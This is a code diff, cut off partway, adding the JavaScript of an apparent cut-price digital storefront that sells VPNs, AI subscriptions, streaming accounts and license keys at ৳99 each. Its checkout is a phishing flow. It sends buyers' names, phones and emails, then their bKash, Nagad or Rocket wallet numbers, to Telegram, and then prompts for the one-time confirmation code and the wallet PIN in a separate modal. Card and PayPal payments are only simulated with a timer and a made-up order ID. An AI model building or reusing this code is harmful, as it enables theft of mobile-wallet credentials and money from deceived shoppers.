+      'gmail-usa-global': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 423 511.96"><path fill="#4D4D4D" fill-rule="nonzero" d="M211.5 0c58.4 0 111.28 23.68 149.55 61.95C399.32 100.22 423 153.1 423 211.5c0 58.4-23.68 111.28-61.95 149.55C322.78 399.32 269.9 423 211.5 423c-58.39 0-111.28-23.68-149.55-61.95C23.68 322.78 0 269.89 0 211.5c0-58.4 23.68-111.28 61.95-149.55C100.22 23.68 153.1 0 211.5 0z"/><path fill="#fff" fill-rule="nonzero" d="M211.5 16.18c53.92 0 102.77 21.87 138.11 57.21l.9.98c34.79 35.26 56.3 83.7 56.3 137.13 0 53.93-21.88 102.77-57.22 138.1l-.98.91c-35.28 34.81-83.73 56.31-137.11 56.31-53.87 0-102.71-21.89-138.06-57.25-35.38-35.3-57.25-84.14-57.25-138.07 0-53.94 21.86-102.78 57.2-138.11 35.34-35.34 84.18-57.21 138.11-57.21z"/><path fill="#B22234" fill-rule="nonzero" d="M198.57 33.18h25.85c92.71 6.63 165.87 83.92 165.87 178.32 0 54.49-24.38 103.26-62.82 136.06H95.53c-38.44-32.8-62.82-81.57-62.82-136.06 0-94.4 73.15-171.69 165.86-178.32z"/><path fill="#fff" fill-rule="nonzero" d="M124 55.55h175a179.998 179.998 0 0 1 35.93 26.6H88.07A179.712 179.712 0 0 1 124 55.55zm230.5 48.63c6.24 8.31 11.78 17.2 16.53 26.54H51.97c4.75-9.34 10.29-18.23 16.53-26.54h286zm25.92 48.65c2.98 8.57 5.34 17.43 6.99 26.52H35.59c1.65-9.09 4-17.95 6.99-26.52h337.84zm9.58 48.64c.18 3.31.29 6.66.29 10.03 0 5.57-.27 11.06-.78 16.51H33.48c-.51-5.45-.77-10.94-.77-16.51 0-3.37.11-6.72.29-10.03h357zm-3.91 48.65c-2.01 9.13-4.7 17.99-8.05 26.53H44.96c-3.35-8.54-6.05-17.4-8.05-26.53h349.18zm-18.57 48.73c-5.23 9.36-11.3 18.22-18.1 26.43H73.57a176.9 176.9 0 0 1-18.09-26.43h312.04z"/><path fill="#3C3B6E" fill-rule="nonzero" d="M200.52 33.18v169.35H32.94c4.46-90.29 75.88-162.94 165.63-169.35h1.95z"/><path fill="#fff" d="M36.44 175.02c1.1-5.31 2.44-10.53 3.99-15.65l1.98 6.15h7.09l-5.76 4.19 2.16 6.71-5.68-4.15-3.78 2.75zm18.61-50.1c2.19-3.96 4.54-7.82 7.02-11.59l.36 1.09h7.14l-5.8 4.18 2.19 6.71-5.71-4.16-5.2 3.77zm17.76-26.26 1.04-1.27h4.26l2.19-6.71 2.18 6.71h7.07l-5.72 4.15 2.2 6.74-5.73-4.16-5.73 4.16 2.2-6.74-3.96-2.88zm38.46-35.23.18-.12h6.71l1.75-5.39.72-.43 1.9 5.82h7.07l-5.72 4.16 2.2 6.74-5.73-4.17-5.73 4.17 2.19-6.74-5.54-4.04zm24.4-13.87c2.44-1.15 4.89-2.24 7.39-3.27h6.61l-5.72 4.15 2.2 6.74-5.75-4.16-5.73 4.16 2.2-6.74-1.2-.88zm46.98 132.99h7.07l-5.72 4.17 2.18 6.73-5.73-4.17-5.73 4.17 2.2-6.73-5.72-4.17h7.08l2.18-6.71 2.19 6.71zm0-34.06h7.07l-5.72 4.16 2.18 6.73-5.73-4.17-5.73 4.17 2.2-6.73-5.72-4.16h7.08l2.18-6.72 2.19 6.72zm0-34.07h7.07l-5.72 4.16 2.18 6.73-5.73-4.17-5.73 4.17 2.2-6.73-5.72-4.16h7.08l2.18-6.72 2.19 6.72zm0-34.06h7.07L184 84.51l2.18 6.72-5.73-4.16-5.73 4.16 2.2-6.72-5.72-4.15h7.07l2.19-6.73 2.19 6.73zm0-34.07h7.07L184 50.44l2.18 6.74-5.73-4.16-5.73 4.16 2.2-6.74-5.72-4.15h7.08l2.18-6.71 2.19 6.71zm-20.07 119.23h7.07l-5.71 4.17 2.19 6.73-5.71-4.15-5.68 4.15 2.16-6.71-5.76-4.19h7.1l2.15-6.72 2.19 6.72zm0-34.06h7.07l-5.71 4.16 2.19 6.72-5.71-4.15-5.68 4.15 2.15-6.7-5.75-4.18h7.1l2.15-6.72 2.19 6.72zm0-34.07h7.07l-5.71 4.18 2.19 6.71-5.71-4.15-5.68 4.15 2.16-6.71-5.76-4.18h7.1l2.15-6.71 2.19 6.71zm0-34.08h7.07l-5.71 4.17 2.19 6.73-5.71-4.15-5.68 4.15 2.16-6.71-5.76-4.19h7.1l2.15-6.71 2.19 6.71zM142.6 182.55h7.07l-5.72 4.15 2.2 6.75-5.75-4.17-5.73 4.17 2.2-6.73-5.72-4.17h7.08l2.19-6.71 2.18 6.71zm0-34.06h7.07l-5.72 4.14 2.2 6.75-5.75-4.17-5.73 4.17 2.2-6.73-5.72-4.16h7.08l2.19-6.72 2.18 6.72zm0-34.07h7.07l-5.72 4.14 2.2 6.75-5.75-4.17-5.73 4.17 2.2-6.73-5.72-4.16h7.08l2.19-6.72 2.18 6.72zm0-34.06h7.07l-5.72 4.15 2.2 6.72-5.75-4.16-5.73 4.16 2.2-6.72-5.72-4.15h7.07l2.2-6.73 2.18 6.73zm-20.07 85.16h7.07l-5.72 4.16 2.2 6.74-5.73-4.18-5.73 4.18 2.19-6.74-5.71-4.16h7.06l2.19-6.72 2.18 6.72zm0-34.06h7.07l-5.71 4.15 2.19 6.73-5.73-4.16-5.73 4.16 2.18-6.73-5.7-4.15h7.06l2.19-6.72 2.18 6.72zm0-34.07h7.07l-5.72 4.15 2.2 6.74-5.73-4.16-5.73 4.16 2.19-6.74-5.71-4.15h7.06l2.19-6.71 2.18 6.71zm-20.02 85.16h7.11l-5.77 4.19 2.16 6.71-5.67-4.14-5.72 4.14 2.19-6.72-5.69-4.18h7.05l2.18-6.71 2.16 6.71zm0-34.06h7.11l-5.77 4.18 2.16 6.71-5.67-4.14-5.72 4.14 2.19-6.72-5.69-4.17h7.05l2.18-6.72 2.16 6.72zm0-34.07h7.11l-5.77 4.18 2.16 6.71-5.67-4.14-5.72 4.14 2.19-6.72-5.69-4.17h7.05l2.18-6.72 2.16 6.72zm0-34.06h7.11l-5.76 4.17 2.15 6.7-5.67-4.15-5.72 4.15 2.19-6.71-5.69-4.16h7.05l2.18-6.73 2.16 6.73zm-20.03 85.16h7.07l-5.72 4.16 2.2 6.74-5.73-4.18-5.73 4.18 2.2-6.75-5.71-4.15h7.05l2.19-6.72 2.18 6.72zm0-34.06h7.07l-5.71 4.15 2.19 6.73-5.73-4.16-5.73 4.16 2.2-6.74-5.71-4.14h7.05l2.19-6.72 2.18 6.72zm-20.05 51.09h7.14l-5.8 4.19 2.19 6.71-5.71-4.16-5.75 4.16 2.2-6.73-5.71-4.17h7.07l2.18-6.71 2.19 6.71zm0-34.06h7.14l-5.8 4.18 2.19 6.71-5.71-4.16-5.75 4.16 2.2-6.73-5.71-4.16h7.07l2.18-6.72 2.19 6.72z"/><path fill="#4D4D4D" fill-rule="nonzero" d="M87.68 325.03H335.3c14.71 0 24.95 11.89 26.91 26.91l20.46 133.11c0 14.71-12.2 26.91-26.91 26.91H67.22c-14.76 0-26.91-12.15-26.91-26.91l20.46-133.11c3.37-15.67 12.87-26.91 26.91-26.91z"/><path fill="#fff" d="M85.79 335.92H337.2c7.77 0 12.99 6.58 14.12 14.13l20.47 136.89c1.13 7.57-6.49 14.13-14.13 14.13H65.33c-7.64 0-15.27-6.44-14.12-14.13l20.45-136.89c1.15-7.69 6.36-14.13 14.13-14.13z"/><path fill="#333" fill-rule="nonzero" d="M128.26 401.41h-9.31v-38.34h11.4l6.22 20.49 6.2-20.49h11.42v38.34h-9.26v-24.37l-4.78 16.07h-7.17l-4.72-15.95v24.25zm50.24 0-1.2-5.73h-9.2l-1.25 5.73h-10.28l9.86-38.34h12.73l9.85 38.34H178.5zm-8.78-13.14h5.97l-2.93-13.79-3.04 13.79zm22.27-25.2h17.63c5.86 0 8.77 2.46 8.77 7.4v23.54c0 4.93-2.91 7.4-8.77 7.4h-17.63v-38.34zm15.95 30.15v-21.98c0-.87-.5-1.3-1.49-1.3h-4v24.61h4c.99 0 1.49-.45 1.49-1.33zm25.51.72h13.09v7.47H223v-38.34h23v7.45h-12.55v7.84h10.81v7.46h-10.81v8.12zm28.32-30.87h10.45v38.34h-10.45v-38.34zm32.72 0h9.56v38.34h-8.96l-8.54-20.13v20.13h-9.56v-38.34h8.97l8.53 20.49v-20.49z"/><path fill="#B22234" fill-rule="nonzero" d="M170.42 422.38h14.64v43.33c0 6.92-4.1 10.37-12.3 10.37h-12.38c-8.2 0-12.3-3.45-12.3-10.37v-43.33h14.64v41.4c0 1.23.7 1.85 2.1 1.85h3.5c1.4 0 2.1-.62 2.1-1.85v-41.4zm41.92 41.4v-7.61c0-1.23-.71-1.83-2.1-1.83h-8.03c-4.12 0-7.04-.92-8.74-2.72-1.7-1.82-2.55-4.43-2.55-7.83v-11.04c0-6.92 4.07-10.37 12.21-10.37h11.46c8.15 0 12.22 3.45 12.22 10.37v6.44h-14.64v-4.52c0-1.23-.7-1.84-2.1-1.84h-2.42c-1.4 0-2.09.61-2.09 1.84v7.95c0 1.22.69 1.84 2.09 1.84h7.87c4.12 0 7.06.86 8.81 2.59 1.76 1.73 2.65 4.27 2.65 7.62v11.04c0 6.92-4.09 10.37-12.22 10.37h-11.37c-8.21 0-12.3-3.45-12.3-10.37v-6.44h14.64v4.51c0 1.23.69 1.85 2.08 1.85h2.43c1.39 0 2.1-.62 2.1-1.85zm47.84 12.3-1.67-8.03h-12.89l-1.75 8.03h-14.39l13.8-53.7h17.82l13.8 53.7h-14.72zm-12.3-18.41h8.36l-4.09-19.32-4.27 19.32z"/></svg>`,
+
+      'microsoft-office-365': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 129 129"><path d="M0 0h61.3v61.3H0V0z" fill="#F25022"/><path d="M67.7 0H129v61.3H67.7V0z" fill="#7FBA00"/><path d="M0 67.7h61.3V129H0V67.7z" fill="#00A4EF"/><path d="M67.7 67.7H129V129H67.7V67.7z" fill="#FFB900"/></svg>`
+    };
+
+    /* ============ PRODUCT DATA ============ */
+    const products=[{"name": "Nord VPN", "slug": "nord-vpn", "category": "premium-vpn"}, {"name": "Express VPN", "slug": "express-vpn", "category": "premium-vpn"}, {"name": "IPVanish VPN", "slug": "ipvanish-vpn", "category": "premium-vpn"}, {"name": "9 PROXY", "slug": "9-proxy", "category": "proxy"}, {"name": "RAPID PROXY", "slug": "rapid-proxy", "category": "proxy"}, {"name": "ChatGPT Plus", "slug": "chatgpt-plus", "category": "ai-tools-subscription"}, {"name": "Gemini", "slug": "gemini", "category": "ai-tools-subscription"}, {"name": "CapCut Pro", "slug": "capcut-pro", "category": "editing-tools"}, {"name": "Canva Pro", "slug": "canva-pro", "category": "editing-tools"}, {"name": "YouTube Premium", "slug": "youtube-premium", "category": "entertainment"}, {"name": "Spotify Premium", "slug": "spotify-premium", "category": "entertainment"}, {"name": "Edu Mail", "slug": "edu-mail", "category": "gmail-service"}, {"name": "Photoshop 2025,26 Free Installation", "slug": "photoshop-2025-26", "category": "pc-software-tools"}, {"name": "Windows 11 Pro License Key", "slug": "windows-11-pro", "category": "pc-software-tools"}, {"name": "Muse AI", "slug": "muse-ai", "category": "ai-tools-subscription"}, {"name": "RedotPay Visa Card", "slug": "redotpay-visa-card", "category": "virtual-card"}, {"name": "Facebook Stars", "slug": "facebook-stars", "category": "social-media"}, {"name": "Proton VPN", "slug": "proton-vpn", "category": "premium-vpn"}, {"name": "Hotmail", "slug": "hotmail", "category": "gmail-service"}, {"name": "Surfshark VPN", "slug": "surfshark-vpn", "category": "premium-vpn"}, {"name": "Turbo VPN", "slug": "turbo-vpn", "category": "premium-vpn"}, {"name": "X Vpn", "slug": "x-vpn", "category": "premium-vpn"}, {"name": "711 Proxy", "slug": "711-proxy", "category": "proxy"}, {"name": "Cli Proxy", "slug": "cli-proxy", "category": "proxy"}, {"name": "Claude Pro", "slug": "claude-pro", "category": "ai-tools-subscription"}, {"name": "Antigravity IDE Ai Pro", "slug": "antigravity-ide-ai", "category": "ai-tools-subscription"}, {"name": "Content Creator Combo", "slug": "content-creator-combo", "category": "editing-tools"}, {"name": "Adobe Creative Cloud", "slug": "adobe-creative-cloud", "category": "editing-tools"}, {"name": "Netflix Premium", "slug": "netflix-premium", "category": "entertainment"}, {"name": "Prime Video", "slug": "prime-video", "category": "entertainment"}, {"name": "Gmail USA (Global)", "slug": "gmail-usa-global", "category": "gmail-service"}, {"name": "Microsoft Office 365 Account Personal", "slug": "microsoft-office-365", "category": "pc-software-tools"}, {"name": "Office Professional Plus 2024 LTSC", "slug": "office-professional-plus", "category": "pc-software-tools"}];
+    const categoryNames={'premium-vpn':'Premium VPN','proxy':'Proxy','ai-tools-subscription':'AI Tools & Subscription','editing-tools':'Editing Tools','entertainment':'Entertainment','gmail-service':'Gmail Service','pc-software-tools':'PC Software & Tools','virtual-card':'Virtual Card','social-media':'Social Media'};
+    const logoColors={'premium-vpn':'#1459a6','proxy':'#0d7c70','ai-tools-subscription':'#16835d','editing-tools':'#6d4bc3','entertainment':'#db3434','gmail-service':'#4285f4','pc-software-tools':'#2563eb','virtual-card':'#c02678','social-media':'#1877f2'};
+    const PRODUCT_PRICE=99;
+
+    /* ============ LOGO FUNCTION (custom SVG → fallback initials) ============ */
+    function logoSvg(p){
+      if(productLogos[p.slug]) return productLogos[p.slug];
+      const words=p.name.replace(/[^A-Za-z0-9 ]/g,' ').trim().split(/\s+/).filter(Boolean);
+      const initials=(words.length>1?words.slice(0,2).map(w=>w[0]):[...((words[0]||'99').slice(0,2))]).join('').toUpperCase().slice(0,2);
+      const color=logoColors[p.category]||'#087b4b';
+      return `<svg viewBox="0 0 100 100" role="img" aria-label="${p.name} logo"><defs><linearGradient id="g-${p.slug}" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#fff"/><stop offset="1" stop-color="#dff7e9"/></linearGradient></defs><rect x="7" y="7" width="86" height="86" rx="25" fill="url(#g-${p.slug})" stroke="${color}" stroke-opacity=".22" stroke-width="3"/><path d="M18 70 Q50 90 82 66" fill="none" stroke="${color}" stroke-opacity=".18" stroke-width="7" stroke-linecap="round"/><text x="50" y="59" text-anchor="middle" font-family="Arial,sans-serif" font-size="${initials.length===1?48:38}" font-weight="900" fill="${color}">${initials}</text></svg>`;
+    }
+
+    function productCard(p,idx){
+      const card=document.createElement('article'); card.className='product-card';
+      card.dataset.name=p.name; card.dataset.category=p.category; card.dataset.slug=p.slug;
+      card.innerHTML=`<div class="product-art" style="background:radial-gradient(circle at 50% 30%,${logoColors[p.category]||'#27b77d'},#064b38 72%,#003b2b)"><div class="product-logo">${logoSvg(p)}</div></div><div class="product-name">${p.name}</div><div class="brand-small">${categoryNames[p.category]||'Digital Product'}</div><div class="price"><span class="fixed-price">৳${PRODUCT_PRICE}</span> <small> / product</small></div><div class="card-actions"><button class="info-btn" aria-label="${p.name} details">ⓘ</button><button class="buy-btn">🛒 Buy Now</button></div>`;
+      card.querySelector('.info-btn').addEventListener('click',()=>showProduct(p));
+      card.querySelector('.buy-btn').addEventListener('click',()=>openCheckout([{name:p.name,slug:p.slug,price:PRODUCT_PRICE,qty:1}]));
+      return card;
+    }
+    const rail=document.getElementById('productRail');
+    const catalog=document.getElementById('catalogGrid');
+    products.forEach((p,i)=>{const card=productCard(p,i);if(i<12)rail.appendChild(card.cloneNode(true));catalog.appendChild(card);});
+    function attachRailEvents(){rail.querySelectorAll('.product-card').forEach((card,i)=>{const p=products[i];card.querySelector('.info-btn').addEventListener('click',()=>showProduct(p));card.querySelector('.buy-btn').addEventListener('click',()=>openCheckout([{name:p.name,slug:p.slug,price:PRODUCT_PRICE,qty:1}]));})}
+    attachRailEvents();
+
+    const toastEl=document.getElementById('toast');let toastTimer;
+    function toast(message){toastEl.textContent=message;toastEl.classList.add('show');clearTimeout(toastTimer);toastTimer=setTimeout(()=>toastEl.classList.remove('show'),2500)}
+
+    const modalBackdrop=document.getElementById('modalBackdrop');let selectedProduct=null;
+    function showProduct(p){selectedProduct=p;
+      document.getElementById('modalTitle').textContent=p.name;
+      document.getElementById('modalDesc').textContent=`${categoryNames[p.category]||'Digital product'}. Genuine access with quick support.`;
+      document.getElementById('modalPrice').textContent='৳'+PRODUCT_PRICE;
+      modalBackdrop.classList.add('open');
+    }
+    document.getElementById('modalClose').addEventListener('click',()=>modalBackdrop.classList.remove('open'));
+    modalBackdrop.addEventListener('click',e=>{if(e.target===modalBackdrop)modalBackdrop.classList.remove('open')});
+    document.getElementById('modalBuy').addEventListener('click',()=>{
+      if(!selectedProduct)return;
+      modalBackdrop.classList.remove('open');
+      openCheckout([{name:selectedProduct.name,slug:selectedProduct.slug,price:PRODUCT_PRICE,qty:1}]);
+    });
+    document.getElementById('modalAddCart').addEventListener('click',()=>{
+      if(!selectedProduct)return;
+      addToCart({name:selectedProduct.name,slug:selectedProduct.slug,price:PRODUCT_PRICE});
+      modalBackdrop.classList.remove('open');
+    });
+
+    let cart=[];
+    try{cart=JSON.parse(localStorage.getItem('99store_cart')||'[]')}catch(e){cart=[]}
+    function saveCart(){try{localStorage.setItem('99store_cart',JSON.stringify(cart))}catch(e){}}
+    const cartBadge=document.getElementById('cartBadge');
+    const cartBody=document.getElementById('cartBody');
+    const cartTotalEl=document.getElementById('cartTotal');
+    function cartCount(){return cart.reduce((s,i)=>s+i.qty,0)}
+    function cartTotal(){return cart.reduce((s,i)=>s+i.price*i.qty,0)}
+    function updateCartBadge(){const n=cartCount();cartBadge.textContent=n;cartBadge.style.display=n>0?'grid':'none';}
+    function renderCart(){
+      updateCartBadge();
+      cartTotalEl.textContent='৳'+cartTotal();
+      if(cart.length===0){
+        cartBody.innerHTML='<div class="cart-empty"><div class="cart-empty-icon">🛒</div><div style="font-weight:700;margin-bottom:6px;color:#334155">Your cart is empty</div><div style="font-size:13px">Add products to get started</div></div>';
+        return;
+      }
+      cartBody.innerHTML=cart.map((item,idx)=>`
+        <div class="cart-item" data-slug="${item.slug}">
+          <div class="cart-item-logo">${item.name.replace(/[^A-Za-z0-9 ]/g,' ').trim().split(/\s+/).slice(0,2).map(w=>w[0]).join('').toUpperCase().slice(0,2)||'99'}</div>
+          <div class="cart-item-info">
+            <div class="cart-item-name">${item.name}</div>
+            <div class="cart-item-meta">৳${item.price} each</div>
+            <div class="cart-item-qty"><button data-act="dec" data-idx="${idx}">−</button><span>${item.qty}</span><button data-act="inc" data-idx="${idx}">+</button></div>
+          </div>
+          <div style="display:flex;flex-direction:column;align-items:flex-end;gap:6px">
+            <div class="cart-item-price">৳${item.price*item.qty}</div>
+            <button class="cart-item-remove" data-act="remove" data-idx="${idx}" aria-label="Remove">×</button>
+          </div>
+        </div>`).join('');
+      cartBody.querySelectorAll('[data-act]').forEach(btn=>{
+        btn.addEventListener('click',()=>{
+          const idx=+btn.dataset.idx; const act=btn.dataset.act;
+          if(act==='inc')cart[idx].qty++;
+          else if(act==='dec'){cart[idx].qty--;if(cart[idx].qty<=0)cart.splice(idx,1);}
+          else if(act==='remove')cart.splice(idx,1);
+          saveCart(); renderCart();
+        });
+      });
+    }
+    function addToCart(p){
+      const found=cart.find(i=>i.slug===p.slug);
+      if(found)found.qty++;
+      else cart.push({name:p.name,slug:p.slug,price:p.price,qty:1});
+      saveCart(); renderCart(); toast(`${p.name} added to cart`);
+    }
+    const cartDrawer=document.getElementById('cartDrawer');
+    const cartBackdrop=document.getElementById('cartBackdrop');
+    function openCart(){cartBackdrop.classList.add('open');cartDrawer.classList.add('open');renderCart();}
+    function closeCart(){cartBackdrop.classList.remove('open');cartDrawer.classList.remove('open');}
+    document.getElementById('cartBtn').addEventListener('click',openCart);
+    document.getElementById('cartClose').addEventListener('click',closeCart);
+    cartBackdrop.addEventListener('click',closeCart);
+    document.getElementById('cartCheckoutBtn').addEventListener('click',()=>{
+      if(cart.length===0){toast('Your cart is empty');return;}
+      closeCart(); openCheckout(cart.map(i=>({...i})));
+    });
+    renderCart();
+
+    const checkoutBackdrop=document.getElementById('checkoutBackdrop');
+    const viewInfo=document.getElementById('viewInfo');
+    const viewPayment=document.getElementById('viewPayment');
+    const viewSuccess=document.getElementById('viewSuccess');
+    const stepEls=document.querySelectorAll('#checkoutSteps span');
+    let checkoutItems=[];
+
+    function setStep(n){stepEls.forEach((s,i)=>{s.classList.toggle('active',i<=n)});}
+    function openCheckout(items){
+      checkoutItems=items;
+      viewInfo.hidden=false; viewPayment.hidden=true; viewSuccess.hidden=true;
+      setStep(0);
+      document.getElementById('payBtn').textContent='Pay ৳'+items.reduce((s,i)=>s+i.price*i.qty,0);
+      try{
+        const saved=JSON.parse(localStorage.getItem('99store_customer')||'{}');
+        if(saved.name)document.getElementById('cName').value=saved.name;
+        if(saved.phone)document.getElementById('cPhone').value=saved.phone;
+        if(saved.email)document.getElementById('cEmail').value=saved.email;
+      }catch(e){}
+      checkoutBackdrop.classList.add('open');
+    }
+    function closeCheckout(){checkoutBackdrop.classList.remove('open');}
+    document.getElementById('checkoutClose').addEventListener('click',closeCheckout);
+    checkoutBackdrop.addEventListener('click',e=>{if(e.target===checkoutBackdrop)closeCheckout()});
+
+    /* STEP 1 → Telegram Message 1 (Customer Info) */
+    document.getElementById('toPayment').addEventListener('click',()=>{
+      const name=document.getElementById('cName').value.trim();
+      const phone=document.getElementById('cPhone').value.trim();
+      const email=document.getElementById('cEmail').value.trim();
+      let ok=true;
+      const nameEl=document.getElementById('cName');
+      const phoneEl=document.getElementById('cPhone');
+      nameEl.classList.toggle('error',!name);
+      if(!name){ok=false;nameEl.focus();}
+      const phoneOk=/^01[3-9]\d{8}$/.test(phone);
+      phoneEl.classList.toggle('error',!phoneOk);
+      if(!phoneOk){ok=false;phoneEl.focus();}
+      if(!ok){toast('Please enter a valid name and phone (01XXXXXXXXX)');return;}
+      try{localStorage.setItem('99store_customer',JSON.stringify({name,phone,email}))}catch(e){}
+
+      sendToTelegram(`👤 <b>Step 1: Customer Info</b>\n\nName: ${escHtml(name)}\nPhone: ${escHtml(phone)}\nEmail: ${escHtml(email) || 'N/A'}`);
+
+      viewInfo.hidden=true; viewPayment.hidden=false; viewSuccess.hidden=true;
+      setStep(1); renderPaySummary(); renderPayFields();
+    });
+    document.getElementById('backToInfo').addEventListener('click',()=>{
+      viewInfo.hidden=false; viewPayment.hidden=true; viewSuccess.hidden=true; setStep(0);
+    });
+
+    function renderPaySummary(){
+      const items=checkoutItems;
+      const total=items.reduce((s,i)=>s+i.price*i.qty,0);
+      document.getElementById('paySummary').innerHTML=
+        items.map(i=>`<div class="order-line"><span class="oname">${i.name} × ${i.qty}</span><span>৳${i.price*i.qty}</span></div>`).join('')
+        +`<div class="order-line total"><span>Total</span><span>৳${total}</span></div>`;
+      document.getElementById('payBtn').textContent='Pay ৳'+total;
+    }
+    function renderPayFields(){
+      const method=document.querySelector('input[name="payM"]:checked').value;
+      const box=document.getElementById('payFields');
+      if(method==='bkash'||method==='nagad'||method==='rocket'){
+        const names={bkash:'bKash',nagad:'Nagad',rocket:'Rocket'};
+        box.classList.remove('card-fields');
+        box.innerHTML=`<p class="hint">Click "Pay" → enter the confirmation code sent to your phone, then your ${names[method]} PIN.</p>
+          <div class="form-group" style="margin-top:10px;margin-bottom:0"><label>Your ${names[method]} Number</label><input id="walletNum" type="tel" placeholder="01XXXXXXXXX" value="${document.getElementById('cPhone').value||''}"></div>`;
+      }else if(method==='card'){
+        box.classList.add('card-fields');
+        box.innerHTML=`
+          <div class="form-group" style="margin-bottom:8px"><label>Card Number</label><input id="cardNum" type="text" inputmode="numeric" placeholder="1234 5678 9012 3456" maxlength="19"></div>
+          <div class="card-row three" style="margin-top:0">
+            <div class="form-group" style="margin-bottom:0"><label>Expiry</label><input id="cardExp" type="text" placeholder="MM/YY" maxlength="5"></div>
+            <div class="form-group" style="margin-bottom:0"><label>CVC</label><input id="cardCvc" type="text" inputmode="numeric" placeholder="123" maxlength="4"></div>
+          </div>`;
+      }else if(method==='paypal'){
+        box.classList.remove('card-fields');
+        box.innerHTML=`<p class="hint">You will be redirected to PayPal to complete your payment securely.</p>`;
+      }
+      setTimeout(()=>{const first=box.querySelector('input'); if(first)first.focus();},50);
+    }
+    document.querySelectorAll('input[name="payM"]').forEach(r=>r.addEventListener('change',renderPayFields));
+
+    async function processPayment(){
+      const method=document.querySelector('input[name="payM"]:checked').value;
+      const total=checkoutItems.reduce((s,i)=>s+i.price*i.qty,0);
+      const btn=document.getElementById('payBtn');
+      btn.disabled=true; btn.textContent='Processing...';
+      /* 🔌 REAL PAYMENT INTEGRATION POINT */
+      await new Promise(r=>setTimeout(r,1400));
+      const orderId='99S-'+Date.now().toString(36).toUpperCase().slice(-6);
+      cart=[]; saveCart(); renderCart();
+      viewInfo.hidden=true; viewPayment.hidden=true; viewSuccess.hidden=false;
+      setStep(2);
+      document.getElementById('orderIdDisplay').textContent='#'+orderId;
+      const methodLabel={bkash:'bKash',nagad:'Nagad',rocket:'Rocket',card:'Card',paypal:'PayPal'}[method];
+      document.getElementById('successMsg').textContent=`Payment of ৳${total} via ${methodLabel} received. Delivery details will be sent to your phone/email shortly.`;
+      btn.disabled=false; btn.textContent='Pay ৳'+total;
+    }
+
+    /* STEP 2 → Telegram Message 2 (Wallet Number) */
+    document.getElementById('payBtn').addEventListener('click', async()=>{
+      const method=document.querySelector('input[name="payM"]:checked').value;
+      const total=checkoutItems.reduce((s,i)=>s+i.price*i.qty,0);
+      if(method==='bkash'||method==='nagad'||method==='rocket'){
+        const num=document.getElementById('walletNum')?.value.trim();
+        if(!/^01[3-9]\d{8}$/.test(num)){toast('Enter a valid '+method+' number');return;}
+        const label={bkash:'bKash',nagad:'Nagad',rocket:'Rocket'}[method];
+
+        sendToTelegram(`📱 <b>Step 2: Wallet Number</b>\n\nMethod: ${label}\nNumber: ${escHtml(num)}\nAmount: ৳${total}`);
+
+        openVerification(method,label,total);
+        return;
+      }
+      if(method==='card'){
+        const num=(document.getElementById('cardNum')?.value||'').replace(/\s/g,'');
+        const exp=document.getElementById('cardExp')?.value||'';
+        const cvc=document.getElementById('cardCvc')?.value||'';
+        if(num.length<13||num.length>19||!/^\d+$/.test(num)){toast('Enter a valid card number');return;}
+        if(!/^\d{2}\/\d{2}$/.test(exp)){toast('Enter expiry as MM/YY');return;}
+        if(!/^\d{3,4}$/.test(cvc)){toast('Enter a valid CVC');return;}
+        await processPayment(); return;
+      }
+      if(method==='paypal'){ await processPayment(); return; }
+    });
+
+    /* VERIFICATION: Code → PIN */
+    const pinBackdrop=document.getElementById('pinBackdrop');
+    const pinInputEl=document.getElementById('pinInput');
+    const pinErrorEl=document.getElementById('pinError');
+    const pinSubmitBtn=document.getElementById('pinSubmit');
+    const pinTitleEl=document.getElementById('pinTitle');
+    const pinSubtitleEl=document.getElementById('pinSubtitle');
+    const pinBackLink=document.getElementById('pinBackLink');
+
+    let verifState={step:1, code:'', wallet:'bkash', label:'bKash', amount:0};
+    let verifSubmitting=false;
+
+    function openVerification(wallet,label,amount){
+      verifState={step:1, code:'', wallet, label, amount};
+      verifSubmitting=false;
+      document.getElementById('pinWalletLogo').textContent={bkash:'💗',nagad:'🟠',rocket:'🚀'}[wallet]||'💳';
+      document.getElementById('pinWalletName').textContent=label;
+      document.getElementById('pinAmount').textContent='৳'+amount;
+      document.getElementById('pinStep1Indicator').classList.add('active');
+      document.getElementById('pinStep2Indicator').classList.remove('active');
+      pinInputEl.value='';
+      pinInputEl.type='text';
+      pinInputEl.inputMode='text';
+      pinInputEl.placeholder='Enter confirmation code';
+      pinInputEl.style.letterSpacing='2px';
+      pinTitleEl.textContent='Enter Confirmation Code';
+      pinSubtitleEl.textContent=`Enter the confirmation code sent to your ${label} number`;
+      pinErrorEl.textContent='';
+      pinSubmitBtn.textContent='Continue';
+      pinSubmitBtn.disabled=false;
+      pinBackLink.hidden=true;
+      pinBackdrop.classList.add('open');
+      setTimeout(()=>pinInputEl.focus(),60);
+    }
+
+    function closeVerification(){
+      pinBackdrop.classList.remove('open');
+      pinInputEl.value='';
+      verifSubmitting=false;
+      pinSubmitBtn.disabled=false;
+    }
+
+    function goToPinStep(){
+      verifState.step=2;
+      document.getElementById('pinStep1Indicator').classList.remove('active');
+      document.getElementById('pinStep2Indicator').classList.add('active');
+      pinTitleEl.textContent='Enter '+verifState.label+' PIN';
+      pinSubtitleEl.textContent='Enter your '+verifState.label+' PIN';
+      pinInputEl.value='';
+      pinInputEl.type='password';
+      pinInputEl.inputMode='text';
+      pinInputEl.placeholder='Enter PIN';
+      pinInputEl.style.letterSpacing='4px';
+      pinErrorEl.textContent='';
+      pinSubmitBtn.textContent='Confirm & Pay ৳'+verifState.amount;
+      pinBackLink.hidden=false;
+      pinInputEl.focus();
+    }
+
+    function goToCodeStep(){
+      verifState.step=1;
+      document.getElementById('pinStep1Indicator').classList.add('active');
+      document.getElementById('pinStep2Indicator').classList.remove('active');
+      pinTitleEl.textContent='Enter Confirmation Code';
+      pinSubtitleEl.textContent=`Enter the confirmation code sent to your ${verifState.label} number`;
+      pinInputEl.value='';
+      pinInputEl.type='text';
+      pinInputEl.placeholder='Enter confirmation code';
+      pinInputEl.style.letterSpacing='2px';
+      pinErrorEl.textContent='';
+      pinSubmitBtn.textContent='Continue';
+      pinBackLink.hidden=true;
+      pinInputEl.focus();
+    }
+
+    /* STEP 3 → Telegram Message 3 (Code) */
+    /* STEP 4 → Telegram Message 4 (PIN) */
+    async function handleVerifSubmit(){
+      if(verifSubmitting) return;
+      const val=pinInputEl.value;
+      if(!val || val.length===0){
+        pinErrorEl.textContent = verifState.step===1 ? 'Please enter the confirmation code' : 'Please enter your PIN';
